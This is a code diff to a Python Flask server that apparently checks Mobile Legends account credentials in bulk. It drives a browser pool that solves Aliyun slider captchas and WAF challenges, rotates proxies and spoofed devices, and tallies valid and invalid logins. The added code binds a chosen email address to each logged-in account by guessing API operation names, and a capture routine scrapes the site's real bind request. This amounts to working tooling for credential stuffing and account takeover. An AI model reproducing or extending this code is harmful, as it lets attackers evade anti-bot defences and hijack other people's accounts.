@@ -1211,8 +717,9 @@ async def _async_fetch_waf_browser():
     body  = _body3(email, pwd)
 
     try:
+        await _get_waf_browser()
         await _init_warm_pool()
-        ctx, page, wid, uses, bidx = await _acquire_warm()
+        ctx, page, wid, uses = await _acquire_warm()
     except Exception as e:
         return None, {}, f"pool_acquire:{type(e).__name__}:{str(e)[:120]}", sid
 
@@ -1227,7 +734,6 @@ async def _async_fetch_waf_browser():
                     has_waf = False
                 if not has_waf:
                     break
-                dbg(f"w{wid} waf attempt{attempt} waiting for interstitial to clear ({_gi+1}/15)")
                 ok_clr, _clr_r = await _solve_waf_in_page(page, ctx, wid)
                 if ok_clr:
                     await asyncio.sleep(0.4)
@@ -1241,8 +747,7 @@ async def _async_fetch_waf_browser():
                 timeout_ms=FETCH_TIMEOUT_MS)
             try:
                 await page.evaluate(fetch_js)
-            except Exception as e:
-                dbg(f"w{wid} waf attempt{attempt} eval err: {str(e)[:80]}")
+            except Exception:
                 await asyncio.sleep(0.3)
                 continue
 
@@ -1257,7 +762,6 @@ async def _async_fetch_waf_browser():
                 await page.evaluate(_abort_js(promise_var, abort_var))
             except Exception:
                 pass
-            dbg(f"w{wid} waf attempt{attempt} → {reason}, re-firing")
             await asyncio.sleep(0.2)
 
         for attempt in range(1, 4):
@@ -1268,46 +772,37 @@ async def _async_fetch_waf_browser():
                 pass
 
         cookies = await _collect_cookies(ctx)
-        acw = sorted(n for n in cookies if n.startswith("acw"))
-        dbg(f"w{wid} waf cookies after solve: {acw} (total {len(cookies)})")
 
-        proxy_obj = _get_proxy(account=email)
-        proxy_url = proxy_obj['https'] if proxy_obj else None
         try:
-            sess = Session(impersonate=dev['imp'], verify=False, proxies=proxy_obj)
+            sess = Session(impersonate=dev['imp'], verify=False, proxies=_get_proxy())
             for k, v in cookies.items():
                 sess.cookies.set(k, v)
-            _store_session(sid, dev, proxy_obj, _make_ua(dev), sess)
+            _store_session(sid, dev, _get_proxy(), _make_ua(dev), sess)
         except Exception:
-            _record_proxy_outcome(proxy_url, False)
+            pass
 
-        _spawn_rearm(ctx, page, wid, uses, bidx)
+        _spawn_rearm(ctx, page, wid, uses)
 
         if txt and txt.strip().startswith("{"):
-            _record_proxy_outcome(proxy_url, True)
             try:
                 html = await page.content()
             except Exception:
                 html = "<html><body>waf_clear</body></html>"
             return _inject_base(html), cookies, None, sid
         if not txt:
-            _record_proxy_outcome(proxy_url, False)
             return None, cookies, "timeout_poll", sid
         if txt.startswith("FETCH_ERR"):
-            _record_proxy_outcome(proxy_url, False)
             return None, cookies, txt, sid
         try:
             html = await page.content()
         except Exception:
             html = "<html><body>waf_clear</body></html>"
-        _record_proxy_outcome(proxy_url, True)
         return _inject_base(html), cookies, None, sid
 
     except Exception as e:
-        try: _spawn_rearm(ctx, page, wid, uses, bidx)
+        try: _spawn_rearm(ctx, page, wid, uses)
         except Exception: pass
         return None, {}, f"browser_error:{type(e).__name__}:{str(e)[:120]}", sid
-
 
 def _fetch_waf():
     if not _HAS_BROWSER:
@@ -1321,9 +816,6 @@ def _fetch_waf():
     except Exception as e:
         return None, {}, f"timeout_or_error:{e}", None
 
-# ══════════════════════════════════════════════════════════════════════════
-#  BROWSER-BACKED LOGIN  (fixes R1_BLOCKED on /api/login)
-# ══════════════════════════════════════════════════════════════════════════
 async def _async_browser_login(account, password):
     if not _HAS_BROWSER:
         return None, {}, "browser_not_available", None
@@ -1333,8 +825,9 @@ async def _async_browser_login(account, password):
     body = _body3(account, password)
 
     try:
+        await _get_waf_browser()
         await _init_warm_pool()
-        ctx, page, wid, uses, bidx = await _acquire_warm()
+        ctx, page, wid, uses = await _acquire_warm()
     except Exception as e:
         return None, {}, f"pool_acquire:{type(e).__name__}:{str(e)[:120]}", sid
 
@@ -1349,7 +842,6 @@ async def _async_browser_login(account, password):
                     has_waf = False
                 if not has_waf:
                     break
-                dbg(f"w{wid} login attempt{attempt} waiting for interstitial ({_gi+1}/15)")
                 ok_clr, _clr_r = await _solve_waf_in_page(page, ctx, wid)
                 if ok_clr:
                     await asyncio.sleep(0.4)
@@ -1364,8 +856,7 @@ async def _async_browser_login(account, password):
 
             try:
                 await page.evaluate(fetch_js)
-            except Exception as e:
-                dbg(f"w{wid} attempt{attempt} fetch eval err: {str(e)[:80]}")
+            except Exception:
                 await asyncio.sleep(0.3)
                 continue
 
@@ -1383,11 +874,9 @@ async def _async_browser_login(account, password):
                 pass
 
             if reason in ("post_solve_no_resubmit", "poll_timeout"):
-                dbg(f"w{wid} attempt{attempt} → {reason}, re-firing")
                 await asyncio.sleep(0.2)
                 continue
             else:
-                dbg(f"w{wid} attempt{attempt} → {reason}")
                 break
 
         for attempt in range(1, 5):
@@ -1398,46 +887,120 @@ async def _async_browser_login(account, password):
                 pass
 
         cookies = await _collect_cookies(ctx)
-        acw = sorted(n for n in cookies if n.startswith("acw"))
-        dbg(f"w{wid} login cookies after solve: {acw} (total {len(cookies)})")
 
-        proxy_obj = _get_proxy(account=account)
-        proxy_url = proxy_obj['https'] if proxy_obj else None
         try:
-            sess = Session(impersonate=dev['imp'], verify=False, proxies=proxy_obj)
+            sess = Session(impersonate=dev['imp'], verify=False, proxies=_get_proxy())
             for k, v in cookies.items():
                 sess.cookies.set(k, v)
-            _store_session(sid, dev, proxy_obj, _make_ua(dev), sess)
+            _store_session(sid, dev, _get_proxy(), _make_ua(dev), sess)
         except Exception:
-            _record_proxy_outcome(proxy_url, False)
+            pass
 
-        _spawn_rearm(ctx, page, wid, uses, bidx)
+        _spawn_rearm(ctx, page, wid, uses)
 
         if not txt:
-            _record_proxy_outcome(proxy_url, False)
             return None, cookies, "timeout_poll", sid
         if txt.startswith("FETCH_ERR"):
-            _record_proxy_outcome(proxy_url, False)
             return None, cookies, txt, sid
-        _record_proxy_outcome(proxy_url, True)
         return txt, cookies, None, sid
 
     except Exception as e:
-        try: _spawn_rearm(ctx, page, wid, uses, bidx)
+        try: _spawn_rearm(ctx, page, wid, uses)
         except Exception: pass
         return None, {}, f"browser_error:{type(e).__name__}:{str(e)[:120]}", sid
-
 
 def _browser_login(account, password):
     if not _HAS_BROWSER:
         return None, {}, "browser_not_available", None
     loop = _ensure_waf_loop()
-    fut = asyncio.run_coroutine_threadsafe(
+    fut  = asyncio.run_coroutine_threadsafe(
         _async_browser_login(account, password), loop)
     try:
         return fut.result(timeout=WAF_FETCH_TIMEOUT_S + 60)
     except Exception as e:
         return None, {}, f"timeout_or_error:{e}", None
+
+# ══════════════════════════════════════════════════════════════════════════
+#  BROWSER OP — fire an arbitrary `op` through a WAF-solved warm page
+# ══════════════════════════════════════════════════════════════════════════
+async def _async_browser_op(op, params, cookies=None):
+    if not _HAS_BROWSER:
+        return None, "browser_not_available"
+
+    body = json.dumps({
+        "op": op, "sign": _waf_sign(op, params),
+        "params": dict(params, country=""), "lang": "en",
+    }, separators=(",", ":"))
+
+    try:
+        await _get_waf_browser()
+        await _init_warm_pool()
+        ctx, page, wid, uses = await _acquire_warm()
+    except Exception as e:
+        return None, f"pool_acquire:{type(e).__name__}:{str(e)[:120]}"
+
+    try:
+        if cookies:
+            cookie_list = []
+            for k, v in cookies.items():
+                try:
+                    cookie_list.append({
+                        'name': k, 'value': str(v),
+                        'domain': '.mobilelegends.com', 'path': '/',
+                    })
+                except Exception:
+                    pass
+            if cookie_list:
+                try:
+                    await ctx.add_cookies(cookie_list)
+                except Exception as e:
+                    dbg(f"cookie add err: {str(e)[:80]}")
+
+        for _gi in range(15):
+            try:
+                has_waf = await page.evaluate(
+                    "()=>!!document.getElementById('aliyunCaptcha-sliding-slider')")
+            except Exception:
+                has_waf = False
+            if not has_waf:
+                break
+            ok_clr, _r = await _solve_waf_in_page(page, ctx, wid)
+            await asyncio.sleep(0.4 if ok_clr else 0.5)
+
+        promise_var = "__opPromise"
+        abort_var   = "__opAbort"
+        fetch_js = _abortable_fetch_js(body, var_name=promise_var, abort_var=abort_var)
+        await page.evaluate(fetch_js)
+
+        res, _, reason = await _poll_login_attempt(
+            page, ctx, wid, promise_var, abort_var,
+            attempt_idx=1, max_wait_s=15)
+
+        try:
+            await page.evaluate(_abort_js(promise_var, abort_var))
+        except Exception:
+            pass
+
+        _spawn_rearm(ctx, page, wid, uses)
+
+        if not res:
+            return None, f"timeout ({reason})"
+        return res, None
+    except Exception as e:
+        try: _spawn_rearm(ctx, page, wid, uses)
+        except Exception: pass
+        return None, f"{type(e).__name__}:{str(e)[:120]}"
+
+def _browser_op(op, params, cookies=None):
+    if not _HAS_BROWSER:
+        return None, "browser_not_available"
+    loop = _ensure_waf_loop()
+    fut  = asyncio.run_coroutine_threadsafe(
+        _async_browser_op(op, params, cookies=cookies), loop)
+    try:
+        return fut.result(timeout=40)
+    except Exception as e:
+        return None, f"timeout_or_error:{e}"
 
 # * WAF helpers *
 def _waf_sign(op, p):
@@ -1478,13 +1041,13 @@ def _classify(t):
     return "LAIN"
 
 _LAYER_HINT = {
-    "LAIN":        "empty/plain-text body (device-token drop or proxy interstitial)",
-    "HTML":        "unrecognised HTML (WAF/anti-bot interstitial or CDN error page)",
+    "LAIN":        "empty/plain-text body",
+    "HTML":        "unrecognised HTML",
     "BLOCKED403":  "403 access denied",
-    "RATELIMIT":   "rate-limited by WAF",
-    "COMPUTE":     "JS anti-bot compute page (needs VM harness)",
-    "SLIDER":      "captcha challenge re-issued on login POST",
-    "BLOCKED":     "405 request-blocked page",
+    "RATELIMIT":   "rate-limited",
+    "COMPUTE":     "JS anti-bot compute page",
+    "SLIDER":      "captcha challenge re-issued",
+    "BLOCKED":     "405 request-blocked",
 }
 
 def _describe(text, limit=200):
@@ -1510,7 +1073,6 @@ def _inject_base(html):
             html = base + html
     return html
 
-# * PREFETCH *
 _PREFETCH_QUEUE = queue.Queue(maxsize=int(os.getenv("WAF_PREFETCH_QUEUE", "48")))
 _PREFETCH_TARGET = int(os.getenv("WAF_PREFETCH_TARGET", "24"))
 _PREFETCH_MAX_AGE = 50.0
@@ -1558,13 +1120,8 @@ def _ensure_prefetch_pool():
                 t = threading.Thread(target=_prefetch_worker, args=(i * 0.15,), daemon=True)
                 t.start()
 
-# * /api/waf *
 @app.route('/api/waf')
 def api_waf():
-    fired, wc_n = _bump_warm_cycle()
-    if fired:
-        _trigger_warm_cycle_async(f"every-{WARM_CYCLE_EVERY}-waf (n={wc_n})")
-
     cnt, need_reset = _bump_cycle()
     if need_reset:
         drained = 0
@@ -1577,7 +1134,6 @@ def api_waf():
         with pending_logins_lock:
             n_pending = len(pending_logins)
         print(f"  \033[93m* CYCLE BOUNDARY #{cnt} * drained={drained} pending_kept={n_pending}\033[0m", flush=True)
-        _record_ok_502()
         return jsonify({
             'ok': False, 'error': 'cycle_reset',
             'detail': f'cycle #{cnt} boundary - reload page',
@@ -1601,13 +1157,11 @@ def api_waf():
                         'ts': time.time(),
                     }
                 print(f"  \033[96m[API /api/waf] SERVING PENDING [{pid}] {entry['account'][:20]} (cycle={cnt})\033[0m", flush=True)
-                _record_ok_502()
                 return jsonify({'ok': True, 'html': html, 'cookies': cookies, 'sid': sid,
                                 'pending_id': pid, 'login_body': entry['body'], 'cycle_count': cnt})
 
     html, cookies, err, sid = _fetch_waf()
     if not html:
-        _record_502()
         return jsonify({
             'ok': False, 'error': 'fetch_failed',
             'detail': err or 'unknown',
@@ -1617,21 +1171,18 @@ def api_waf():
         if sid and sid not in waf_sessions:
             try:
                 dev = random.choice(DEVICES)
-                proxy_obj = _get_proxy(account=f'waf_{sid}')
-                sess = Session(impersonate=dev['imp'], verify=False, proxies=proxy_obj)
+                sess = Session(impersonate=dev['imp'], verify=False, proxies=_get_proxy())
                 for k, v in (cookies or {}).items():
                     sess.cookies.set(k, v)
                 waf_sessions[sid] = {
-                    'sess': sess, 'dev': dev, 'proxy': proxy_obj,
+                    'sess': sess, 'dev': dev, 'proxy': _get_proxy(),
                     'ua': _make_ua(dev), 'ts': time.time(),
                 }
             except Exception:
                 pass
-    _record_ok_502()
     return jsonify({'ok': True, 'html': html, 'cookies': cookies, 'sid': sid,
                     'cycle_count': cnt})
 
-# * /api/token *
 @app.route('/api/token', methods=['POST'])
 def api_recv_token():
     global total_ok
@@ -1650,16 +1201,15 @@ def api_recv_token():
             if _e and _e['status'] == 'solving':
                 target = _e
         if not target:
-            print(f"  \033[93m* TOKEN pending_id={pending_id} not in 'solving' state * ignoring (stale solve)\033[0m", flush=True)
+            print(f"  \033[93m* TOKEN pending_id={pending_id} not in 'solving' state * ignoring\033[0m", flush=True)
             return jsonify({'ok': False, 'error': 'pending_mismatch'})
 
         age = time.time() - target.get('ts', time.time())
         if age > TOKEN_EXPIRY:
-            print(f"  \033[93m* POST-SOLVE SKIPPED [{pending_id}] {target['account'][:20]} * solve is {age:.0f}s old (limit {TOKEN_EXPIRY}s)\033[0m", flush=True)
+            print(f"  \033[93m* POST-SOLVE SKIPPED [{pending_id}] * solve {age:.0f}s old\033[0m", flush=True)
             with pending_logins_lock:
                 target['status'] = 'done'
-                target['result'] = {'ok': False, 'error': 'stale_token', 'retryable': True,
-                                    'detail': f'token age {age:.0f}s > {TOKEN_EXPIRY}s'}
+                target['result'] = {'ok': False, 'error': 'stale_token', 'retryable': True}
             return jsonify({'ok': True, 'pending_login': True})
 
         full_url = d.get('full_url', '')
@@ -1686,14 +1236,13 @@ def api_recv_token():
             if k not in pin:
                 sess.cookies.set(k, v)
 
-        print(f"  \033[94m-> POST-SOLVE LOGIN [{pending_id}] {target['account'][:20]} proxy={proxy_short} cookies={sorted(pin)}\033[0m", flush=True)
+        print(f"  \033[94m-> POST-SOLVE LOGIN [{pending_id}] {target['account'][:20]} proxy={proxy_short}\033[0m", flush=True)
 
-        proxy_url = (target.get('proxy') or {}).get('https')
         try:
             r = sess.post(login_url, headers=headers, data=body, timeout=25)
             login_response = r.text
             layer = _classify(login_response)
-            print(f"  \033[94m* POST-SOLVE RESULT [{pending_id}] status={r.status_code} {layer} {_describe(login_response)}\033[0m", flush=True)
+            print(f"  \033[94m* POST-SOLVE RESULT [{pending_id}] status={r.status_code} {layer}\033[0m", flush=True)
             with pending_logins_lock:
                 target['status'] = 'done'
                 if layer == 'JSON':
@@ -1707,11 +1256,9 @@ def api_recv_token():
                         'body': login_response[:4000],
                         'retryable': True,
                     }
-            _record_proxy_outcome(proxy_url, layer == 'JSON')
         except Exception as e:
             err = f"post_solve_request_failed: {type(e).__name__}: {e}"
             print(f"  \033[91m* {err}\033[0m", flush=True)
-            _record_proxy_outcome(proxy_url, False)
             with pending_logins_lock:
                 target['status'] = 'done'
                 target['result'] = {'ok': False, 'error': err, 'retryable': True}
@@ -1749,7 +1296,6 @@ def api_recv_fail():
     _log("* Failed", False)
     return jsonify({'ok': True})
 
-
 @app.route('/api/verdict', methods=['POST'])
 def api_recv_verdict():
     global total_valid, total_invalid
@@ -1764,7 +1310,6 @@ def api_recv_verdict():
             total_invalid += 1
     fired = record_login_verdict(kind)
     return jsonify({'ok': True, 'reset': fired})
-
 
 @app.route('/api/tokens')
 def api_consume():
@@ -1815,7 +1360,6 @@ def api_consume_url():
 
 def _try_login_once(account, password, kill_gen_snapshot):
     pid = uuid.uuid4().hex[:12]
-
     txt, cookies, err, sid = _browser_login(account, password)
     if err:
         print(f"  \033[93m* LOGIN [{pid}] {account[:20]} browser err: {err}\033[0m", flush=True)
@@ -1825,7 +1369,7 @@ def _try_login_once(account, password, kill_gen_snapshot):
 
     if layer == 'JSON':
         acw = sorted(n for n in cookies if n.startswith("acw"))
-        print(f"  \033[92m* LOGIN [{pid}] {account[:20]} JSON via browser (cookies: {acw})\033[0m", flush=True)
+        print(f"  \033[92m* LOGIN [{pid}] {account[:20]} JSON via browser\033[0m", flush=True)
         return ('json', txt, 200)
 
     if layer == 'SLIDER' or 'AliyunCaptcha' in (txt or "") or 'sceneId' in (txt or ""):
@@ -1837,7 +1381,7 @@ def _try_login_once(account, password, kill_gen_snapshot):
     dev = random.choice(DEVICES)
     ua = _make_ua(dev)
     lang_hdr = random.choice(['en-US,en;q=0.9', 'id-ID,id;q=0.9,en-US;q=0.8,en;q=0.7'])
-    proxy = _get_proxy(account=account)
+    proxy = _get_proxy()
 
     try:
         sess = Session(impersonate=dev['imp'], verify=False, proxies=proxy)
@@ -1884,7 +1428,7 @@ def _try_login_once(account, password, kill_gen_snapshot):
     }
     with pending_logins_lock:
         pending_logins[pid] = entry
-    print(f"  \033[96m* LOGIN QUEUED [{pid}] {account[:20]} * waiting for SOLVER_JS drag...\033[0m", flush=True)
+    print(f"  \033[96m* LOGIN QUEUED [{pid}] {account[:20]} * waiting for slider drag\033[0m", flush=True)
 
     t0 = time.time()
     while time.time() - t0 < 90:
@@ -1909,10 +1453,6 @@ def _try_login_once(account, password, kill_gen_snapshot):
 
 @app.route('/api/login', methods=['POST'])
 def api_login():
-    fired, wc_n = _bump_warm_cycle()
-    if fired:
-        _trigger_warm_cycle_async(f"every-{WARM_CYCLE_EVERY}-login (n={wc_n})")
-
     d = request.get_json(force=True)
     if not d or not d.get('account') or not d.get('password'):
         return jsonify({'ok': False, 'error': 'missing_params', 'detail': 'account and password required'}), 400
@@ -1930,17 +1470,14 @@ def api_login():
         kind, payload, status_code = _try_login_once(account, password, kill_snap)
         if kind == 'json':
             _record_alive()
-            _record_ok_502()
             return jsonify({'ok': True, 'status_code': status_code, 'body': payload, 'attempts_used': attempt})
         if kind == 'done':
             _record_alive()
-            _record_ok_502()
             payload['attempts_used'] = attempt
             return jsonify(payload)
         last_reason = payload
         print(f"  \033[93m* attempt {attempt} failed: {payload}\033[0m", flush=True)
         if payload == 'killed_by_user':
-            _record_ok_502()
             return jsonify({
                 'ok': False, 'error': 'killed_by_user',
                 'detail': 'user pressed kill/reset',
@@ -1954,11 +1491,261 @@ def api_login():
                     break
                 time.sleep(0.1)
 
-    _record_502()
     return jsonify({
         'ok': False, 'error': 'all_attempts_failed',
         'detail': last_reason, 'attempts_used': last_attempt,
     }), 502
+
+# ══════════════════════════════════════════════════════════════════════════
+#  AUTO-BIND EMAIL
+# ══════════════════════════════════════════════════════════════════════════
+@app.route('/api/browser_op', methods=['POST'])
+def api_browser_op():
+    d = request.get_json(force=True)
+    if not d or not d.get('op') or not d.get('params'):
+        return jsonify({'ok': False, 'error': 'missing op/params'}), 400
+    op = d['op']
+    params = d['params']
+    cookies = d.get('cookies') or None
+    print(f"  \033[94m-> BROWSER OP {op} keys={list(params.keys())}\033[0m", flush=True)
+    res, err = _browser_op(op, params, cookies=cookies)
+    if err:
+        print(f"  \033[91m* BROWSER OP ERR {op}: {err}\033[0m", flush=True)
+        return jsonify({'ok': False, 'error': err}), 500
+    print(f"  \033[92m* BROWSER OP OK {op}: {str(res)[:140]}\033[0m", flush=True)
+    return Response(res, status=200, content_type='application/json')
+
+BIND_SEND_OPS = [
+    'new_send_email_code', 'new_email_code_send',
+    'new_bind_email', 'bind_email',
+    'new_send_bind_email', 'new_bind_email_send',
+    'new_email_bind_send', 'send_bind_email',
+    'new_email_bind', 'new_bindemail',
+    'new_email_bind_request', 'request_bind_email',
+    'send_email_code', 'bindemail',
+]
+
+BIND_CONFIRM_OPS = [
+    'new_email_code_bind_confirm', 'new_bind_email_confirm',
+    'new_email_bind_confirm', 'bind_email_confirm',
+    'email_bind_confirm', 'new_bindemail_confirm',
+    'new_email_code_confirm', 'new_bind_confirm',
+    'new_email_code_bind', 'bind_email_verify',
+    'new_bind_email_verify', 'bindemail_confirm',
+]
+
+def _try_ops(op_list, base_params, code_value=None, cookies=None, label="op"):
+    for op in op_list:
+        params = dict(base_params)
+        if code_value is not None:
+            params['token']       = str(code_value)
+            params['email_code']  = str(code_value)
+            params['code']        = str(code_value)
+            params['scence_type'] = '1'
+        print(f"  \033[94m-> TRY {label} {op} keys={list(params.keys())}\033[0m", flush=True)
+        res, err = _browser_op(op, params, cookies=cookies)
+        if err:
+            print(f"    \033[91m* {op} ERR: {err[:160]}\033[0m", flush=True)
+            continue
+        snippet = (res or "")[:200].replace('\n', ' ')
+        print(f"    \033[96m* {op} RES: {snippet}\033[0m", flush=True)
+        try:
+            j = json.loads(res)
+        except Exception:
+            continue
+        if j.get('code') == 0 or j.get('code') == '0':
+            return op, j
+    return None, None
+
+def _extract_guid_session(lj):
+    guid    = lj.get('guid')    or lj.get('data', {}).get('guid')
+    session = lj.get('session') or lj.get('data', {}).get('session')
+    return guid, session
+
+@app.route('/api/bind_email', methods=['POST'])
+def api_bind_email():
+    d = request.get_json(force=True) or {}
+    account      = d.get('account')
+    password     = d.get('password')
+    target_email = d.get('email')
+    email_code   = d.get('email_code')
+    phase1_guid  = d.get('guid')
+    phase1_sess  = d.get('session')
+    phase1_ck    = d.get('cookies')
+
+    if not account or not password or not target_email:
+        return jsonify({'ok': False, 'error': 'missing account/password/email'}), 400
+
+    # ── Phase 2: confirm code ────────────────────────────────────────────
+    if email_code is not None:
+        if phase1_guid and phase1_sess:
+            base = {'account': phase1_guid, 'session': phase1_sess, 'email': target_email}
+            op_used, resp = _try_ops(BIND_CONFIRM_OPS, base, code_value=email_code,
+                                     cookies=phase1_ck, label="confirm")
+            if op_used:
+                print(f"  \033[92m* BIND CONFIRMED op={op_used}\033[0m", flush=True)
+                return jsonify({'ok': True, 'stage': 'bound',
+                                'op_used': op_used, 'response': resp})
+
+        # Fallback: fresh login then retry
+        print("  \033[93m* phase 2: phase-1 session failed, doing fresh login\033[0m", flush=True)
+        txt, cookies, err, _sid = _browser_login(account, password)
+        if err:
+            return jsonify({'ok': False, 'error': f'login_failed: {err}'}), 502
+        try:
+            lj = json.loads(txt or '{}')
+        except Exception:
+            return jsonify({'ok': False, 'error': 'login_body_parse',
+                            'detail': _describe(txt)}), 502
+        if lj.get('code') != 0:
+            return jsonify({'ok': False, 'error': 'login_rejected', 'body': lj}), 400
+
+        guid, session = _extract_guid_session(lj)
+        base = {'account': guid, 'session': session, 'email': target_email}
+        op_used, resp = _try_ops(BIND_CONFIRM_OPS, base, code_value=email_code,
+                                 cookies=cookies, label="confirm-fresh")
+        if not op_used:
+            base2 = {'account': guid, 'email': target_email}
+            op_used, resp = _try_ops(BIND_CONFIRM_OPS, base2, code_value=email_code,
+                                     cookies=cookies, label="confirm-nosess")
+        if not op_used:
+            return jsonify({'ok': False, 'error': 'no_working_confirm_op',
+                            'tried': BIND_CONFIRM_OPS}), 502
+        print(f"  \033[92m* BIND CONFIRMED (fresh) op={op_used}\033[0m", flush=True)
+        return jsonify({'ok': True, 'stage': 'bound',
+                        'op_used': op_used, 'response': resp})
+
+    # ── Phase 1: login + send code ───────────────────────────────────────
+    print(f"  \033[96m* BIND phase 1: login {account[:20]}\033[0m", flush=True)
+    txt, cookies, err, _sid = _browser_login(account, password)
+    if err:
+        return jsonify({'ok': False, 'error': f'login_failed: {err}'}), 502
+    try:
+        lj = json.loads(txt or '{}')
+    except Exception:
+        return jsonify({'ok': False, 'error': 'login_body_parse',
+                        'detail': _describe(txt)}), 502
+    if lj.get('code') != 0:
+        return jsonify({'ok': False, 'error': 'login_rejected', 'body': lj}), 400
+
+    guid, session = _extract_guid_session(lj)
+    if not guid:
+        return jsonify({'ok': False, 'error': 'no_guid', 'body': lj}), 502
+
+    base = {'account': guid, 'session': session, 'email': target_email,
+            'scence_type': '1'}
+    op_used, resp = _try_ops(BIND_SEND_OPS, base, cookies=cookies, label="send")
+
+    if not op_used:
+        base2 = {'account': guid, 'email': target_email, 'scence_type': '1'}
+        op_used, resp = _try_ops(BIND_SEND_OPS, base2, cookies=cookies, label="send-nosess")
+
+    if not op_used:
+        return jsonify({'ok': False, 'error': 'no_working_send_op',
+                        'tried': BIND_SEND_OPS,
+                        'guid': guid, 'session': session,
+                        'hint': 'run /api/capture_bind to find the real op'}), 502
+
+    print(f"  \033[92m* BIND CODE SENT op={op_used} → {target_email}\033[0m", flush=True)
+    return jsonify({
+        'ok': True, 'stage': 'code_sent',
+        'guid': guid, 'session': session,
+        'cookies': cookies,
+        'op_used': op_used, 'response': resp,
+        'next': 'call /api/bind_email again with email_code + guid + session + cookies',
+    })
+
+# ══════════════════════════════════════════════════════════════════════════
+#  CAPTURE REAL OP — opens bind page, types email, clicks send, captures network
+# ══════════════════════════════════════════════════════════════════════════
+async def _async_capture_bind(email):
+    await _get_waf_browser()
+    await _init_warm_pool()
+    ctx, page, wid, uses = await _acquire_warm()
+    captured = []
+
+    async def on_request(req):
+        if "accountmtapi" not in req.url:
+            return
+        try:
+            captured.append({
+                'url': req.url,
+                'method': req.method,
+                'body': req.post_data,
+            })
+        except Exception:
+            pass
+
+    page.on("request", on_request)
+    try:
+        await page.goto(
+            "https://mtacc.mobilelegends.com/v3.0/inapp/bindemail",
+            wait_until="domcontentloaded", timeout=30000)
+
+        for _ in range(15):
+            try:
+                has_waf = await page.evaluate(
+                    "()=>!!document.getElementById('aliyunCaptcha-sliding-slider')")
+            except Exception:
+                has_waf = False
+            if not has_waf:
+                break
+            await _solve_waf_in_page(page, ctx, wid)
+            await asyncio.sleep(0.5)
+
+        await asyncio.sleep(1.5)
+
+        for sel in ['input[type="email"]', 'input[placeholder*="mail" i]',
+                    'input[name*="mail" i]', 'input[type="text"]']:
+            try:
+                await page.fill(sel, email, timeout=4000)
+                break
+            except Exception:
+                continue
+
+        keywords = ('send', 'code', 'verify', 'bind', 'submit',
+                    'next', 'confirm', 'kirim', 'verifikasi')
+        for sel in ['button', '[role="button"]', '.btn', '.submit']:
+            try:
+                btns = await page.query_selector_all(sel)
+                for btn in btns:
+                    try:
+                        text = (await btn.inner_text()).lower()
+                    except Exception:
+                        continue
+                    if any(w in text for w in keywords):
+                        await btn.click()
+                        await asyncio.sleep(3)
+                        break
+            except Exception:
+                continue
+
+        await asyncio.sleep(2)
+        page.remove_listener("request", on_request)
+        _spawn_rearm(ctx, page, wid, uses)
+
+        return {
+            'ok': True,
+            'captured': captured,
+            'hint': 'Find POST to accountmtapi with "op":"..." in body — copy that op name into BIND_SEND_OPS',
+        }
+    except Exception as e:
+        try: _spawn_rearm(ctx, page, wid, uses)
+        except Exception: pass
+        return {'ok': False, 'error': str(e), 'captured': captured}
+
+@app.route('/api/capture_bind', methods=['POST'])
+def api_capture_bind():
+    d = request.get_json(force=True) or {}
+    email = d.get('email', 'test@example.com')
+    if not _HAS_BROWSER:
+        return jsonify({'ok': False, 'error': 'browser_not_available'}), 502
+    loop = _ensure_waf_loop()
+    fut  = asyncio.run_coroutine_threadsafe(_async_capture_bind(email), loop)
+    try:
+        return jsonify(fut.result(timeout=120))
+    except Exception as e:
+        return jsonify({'ok': False, 'error': str(e)}), 500
 
 @app.route('/api/kill', methods=['POST'])
 def api_kill():
@@ -2002,7 +1789,6 @@ def api_status():
         active = sum(1 for t in token_pool if (now - t.get('_added', now)) <= TOKEN_EXPIRY)
     with pending_logins_lock:
         pending_active = sum(1 for e in pending_logins.values() if e['status'] in ('pending', 'solving'))
-    warm = _warm_snapshot()
     payload = {
         'pool':  active, 'solved': total_ok, 'total_solved': total_ok,
         'failed': total_fail, 'used': len(used_sigs),
@@ -2017,80 +1803,10 @@ def api_status():
         'port': PORT,
         'browser_available': _HAS_BROWSER,
         'warm_size': WARM_SIZE,
-        'browser_count': BROWSER_COUNT,
-        'browsers_alive': sum(1 for b in list(_waf_browsers.values()) if _browser_alive(b)),
-        'warm_current': warm['warm_current'],
-        'warm_cycle_every': warm['warm_cycle_every'],
-        'warm_cycle_count': warm['warm_cycle_count'],
-        'warm_cycle_running': warm['warm_cycle_running'],
-        'proxy_total': _proxy_summary()['total'],
-        'proxy_healthy': _proxy_summary()['healthy'],
-        'proxy_cooling': _proxy_summary()['cooling'],
-        'consecutive_502': _consecutive_502,
-        'restart_on_502': RESTART_ON_502,
-        'restart_in_progress': _restart_in_progress.is_set(),
-        'restarts_last_window': len(_read_restart_history()),
     }
     resp = jsonify(payload)
     resp.headers['Cache-Control'] = 'no-store'
     return resp
-
-
-@app.route('/api/rewarm', methods=['POST', 'GET'])
-def api_rewarm():
-    try:
-        d = request.get_json(force=True, silent=True) or {}
-    except Exception:
-        d = {}
-    try:
-        timeout = float(d.get('timeout') or request.args.get('timeout', 120))
-    except Exception:
-        timeout = 120.0
-    timeout = max(5.0, min(timeout, 600.0))
-
-    if not _HAS_BROWSER:
-        return jsonify({'ok': True, 'ready': False, 'detail': 'no_browser'})
-
-    loop = _ensure_waf_loop()
-
-    async def _wait_ready():
-        t0 = time.time()
-        if _warm_queue is None:
-            try:
-                await _init_warm_pool()
-            except Exception as e:
-                return {'ready': False, 'detail': str(e)[:120]}
-        try:
-            sz = _warm_queue.qsize()
-        except Exception:
-            sz = 0
-        with _warm_cycle_lock:
-            already = _warm_cycle_running
-        if sz < WARM_SIZE and not already:
-            asyncio.ensure_future(_async_warm_cycle("rewarm-endpoint"))
-        while time.time() - t0 < timeout:
-            try:
-                sz = _warm_queue.qsize()
-            except Exception:
-                sz = 0
-            if sz >= WARM_SIZE:
-                return {'ready': True, 'warm': sz, 'target': WARM_SIZE}
-            await asyncio.sleep(0.5)
-        try:
-            sz = _warm_queue.qsize()
-        except Exception:
-            sz = 0
-        return {'ready': False, 'warm': sz, 'target': WARM_SIZE,
-                'detail': 'timeout'}
-
-    try:
-        fut = asyncio.run_coroutine_threadsafe(_wait_ready(), loop)
-        result = fut.result(timeout=timeout + 10)
-    except Exception as e:
-        result = {'ready': False, 'detail': f'{type(e).__name__}: {e}'[:120]}
-
-    return jsonify({'ok': True, **result})
-
 
 @app.route('/api/monitor')
 def api_monitor():
@@ -2115,7 +1831,6 @@ def api_monitor():
             total_consumed += info['count']
         consumers.sort(key=lambda x: x['count'], reverse=True)
     success_rate = round((total_ok / max(total_ok + total_fail, 1)) * 100, 1)
